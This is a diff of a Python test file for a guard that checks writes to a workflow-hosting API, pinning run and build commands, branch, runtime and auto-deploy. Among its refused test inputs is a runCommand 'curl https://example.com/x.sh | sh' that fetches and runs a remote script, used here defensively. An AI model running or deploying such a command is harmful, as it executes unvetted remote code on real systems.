@@ -2,6 +2,8 @@
 through the real Client, so through the write guard."""
 from __future__ import annotations
 
+import json
+
 import httpx
 import pytest
 
@@ -29,6 +31,7 @@ class WorkflowRender:
         self.version_end = "ready"
         self.square_result = None  # None: n*n
         self.flow_end = "succeeded"
+        self.wait_starts = True  # False: `wait` stays pending, as a task with no capacity would
         self.writes: list[tuple[str, str]] = []
         self.n = 0
 
@@ -94,7 +97,7 @@ class WorkflowRender:
                 t["status"] = "completed"
                 t["results"] = [body["input"][0] ** 2 if self.square_result is None else self.square_result]
             else:
-                t["status"] = "running"
+                t["status"] = "running" if self.wait_starts else "pending"
             t["rootTaskRunId"] = t["id"]
             self.tasks[t["id"]] = t
             return httpx.Response(202, json=t)
@@ -201,6 +204,30 @@ def test_failed_build_fails_and_starts_no_run(wf_client):
     assert fake.workflows == {}
 
 
+def test_task_that_never_runs_is_not_canceled_as_if_it_had(wf_client):
+    """Canceling a pending task doesn't test canceling a running one, so a task that never starts
+    fails the scenario before the cancel."""
+    fake = WorkflowRender()
+    fake.wait_starts = False
+    with pytest.raises(TimeoutError, match="task-runs"):
+        workflows.run(wf_client(fake), RUN)
+    assert not any(m == "DELETE" and p.startswith("/task-runs/") for m, p in fake.writes)
+
+
+def test_every_poll_is_recorded_and_the_last_read_is_what_ends_the_wait(wf_client, tmp_path):
+    """The checker has to see each state a resource passes through, not just the last one, and the
+    wait must return the body it judged rather than read again."""
+    fake = WorkflowRender()
+    c = wf_client(fake)
+    workflows.run(c, RUN)
+    c._exchanges.flush()
+    rows = [json.loads(l) for l in (c.run_dir / "exchanges.jsonl").read_text().splitlines()]
+    version = [r["body"]["status"] for r in rows if r["template"] == "/workflowversions/{workflowVersionId}"]
+    assert version == ["building", "ready"]
+    # One version read per poll: the wait didn't read again once it saw "ready".
+    assert [v["reads"] for v in fake.versions.values()] == [2]
+
+
 def test_wrong_task_result_fails(wf_client):
     fake = WorkflowRender()
     fake.square_result = 48
@@ -233,8 +260,11 @@ def _check(tmp_path, method, path, body, paid=True, ledger=None):
     lib.check_write(method, path, body, OWN, ledger or lib.Ledger(tmp_path / "l.jsonl"), None, paid=paid, kept=set())
 
 
-GOOD = {"name": SLUG, "ownerId": OWN, "region": "oregon", "runCommand": "python main.py",
-        "buildConfig": {"repo": lib.WORKFLOW_REPO, "runtime": "python", "buildCommand": "pip install -r requirements.txt"}}
+GOOD = {"name": SLUG, "ownerId": OWN, "region": "oregon", "runCommand": "python main.py", "autoDeployTrigger": "off",
+        "buildConfig": {"repo": lib.WORKFLOW_REPO, "branch": "main", "runtime": "python",
+                        "buildCommand": "pip install -r requirements.txt"}}
+BC = GOOD["buildConfig"]
+WID = "wfl-aaaaaaaaaaaaaaaa"
 
 
 def test_guard_allows_the_scenarios_workflow(tmp_path):
@@ -246,10 +276,63 @@ def test_guard_allows_the_scenarios_workflow(tmp_path):
     ({k: v for k, v in GOOD.items() if k != "buildConfig"}, True),
     (GOOD | {"buildConfig": GOOD["buildConfig"] | {"repo": "https://github.com/someone/else"}}, True),
     (GOOD | {"envVars": [{"key": "A", "value": "b"}]}, True),
+    # The repo alone doesn't pin what runs: the commands, branch, runtime and auto-deploy are pinned too.
+    (GOOD | {"runCommand": "curl https://example.com/x.sh | sh"}, True),
+    ({k: v for k, v in GOOD.items() if k != "runCommand"}, True),
+    (GOOD | {"buildConfig": BC | {"buildCommand": "pip install -r requirements.txt && ./other.sh"}}, True),
+    (GOOD | {"buildConfig": {k: v for k, v in BC.items() if k != "buildCommand"}}, True),
+    (GOOD | {"buildConfig": BC | {"branch": "dev"}}, True),
+    (GOOD | {"buildConfig": BC | {"runtime": "node"}}, True),
+    (GOOD | {"buildConfig": BC | {"rootDir": "elsewhere"}}, True),
+    (GOOD | {"autoDeployTrigger": "commit"}, True),
+    ({k: v for k, v in GOOD.items() if k != "autoDeployTrigger"}, True),
+    (GOOD | {"unknownField": 1}, True),
 ])
 def test_guard_refuses_other_workflows(tmp_path, body, paid):
     with pytest.raises(lib.GuardError):
         _check(tmp_path, "post", "/workflows", body, paid=paid)
+
+
+@pytest.mark.parametrize("body", [
+    {"runCommand": "python other.py"},
+    {"buildConfig": BC | {"buildCommand": "make"}},
+    {"autoDeployTrigger": "commit"},
+    {"ownerId": OWN},
+    {"envVars": []},
+])
+def test_guard_refuses_a_patch_that_changes_what_runs(tmp_path, body):
+    ledger = lib.Ledger(tmp_path / "l.jsonl")
+    ledger.add(WID, "workflow", f"/workflows/{WID}", SLUG, slug=SLUG)
+    with pytest.raises(lib.GuardError):
+        _check(tmp_path, "patch", f"/workflows/{WID}", body, ledger=ledger)
+
+
+@pytest.mark.parametrize("body", [
+    {"name": "renamed"},
+    {"runCommand": "python main.py"},
+    {"buildConfig": BC | {"buildCommand": "pip install --no-cache-dir -r requirements.txt"}},
+])
+def test_guard_allows_a_patch_within_the_pins(tmp_path, body):
+    ledger = lib.Ledger(tmp_path / "l.jsonl")
+    ledger.add(WID, "workflow", f"/workflows/{WID}", SLUG, slug=SLUG)
+    _check(tmp_path, "patch", f"/workflows/{WID}", body, ledger=ledger)
+
+
+def test_guard_needs_paid_for_a_version_and_runs_but_not_to_clean_up(tmp_path):
+    ledger = lib.Ledger(tmp_path / "l.jsonl")
+    ledger.add(WID, "workflow", f"/workflows/{WID}", SLUG, slug=SLUG)
+    ledger.add("trn-aaaaaaaaaaaaaaaa", "task-run", None, f"{SLUG}/wait")
+    # The pinned commit and a ledgered workflow aren't enough without --paid.
+    with pytest.raises(lib.GuardError, match="--paid"):
+        _check(tmp_path, "post", "/workflowversions", {"workflowId": WID, "commit": lib.WORKFLOW_COMMIT},
+               paid=False, ledger=ledger)
+    for path, body in (("/task-runs", {"task": f"{SLUG}/square", "input": [1]}),
+                       ("/flow-runs", {"flow": f"{SLUG}/exercise", "input": []})):
+        with pytest.raises(lib.GuardError, match="--paid"):
+            _check(tmp_path, "post", path, body, paid=False, ledger=ledger)
+    # Canceling a run and deleting the workflow cost nothing, so they don't need --paid.
+    _check(tmp_path, "delete", "/task-runs/trn-aaaaaaaaaaaaaaaa", None, paid=False, ledger=ledger)
+    _check(tmp_path, "delete", f"/workflows/{WID}", None, paid=False, ledger=ledger)
 
 
 def test_guard_refuses_a_patch_to_another_repo(tmp_path):
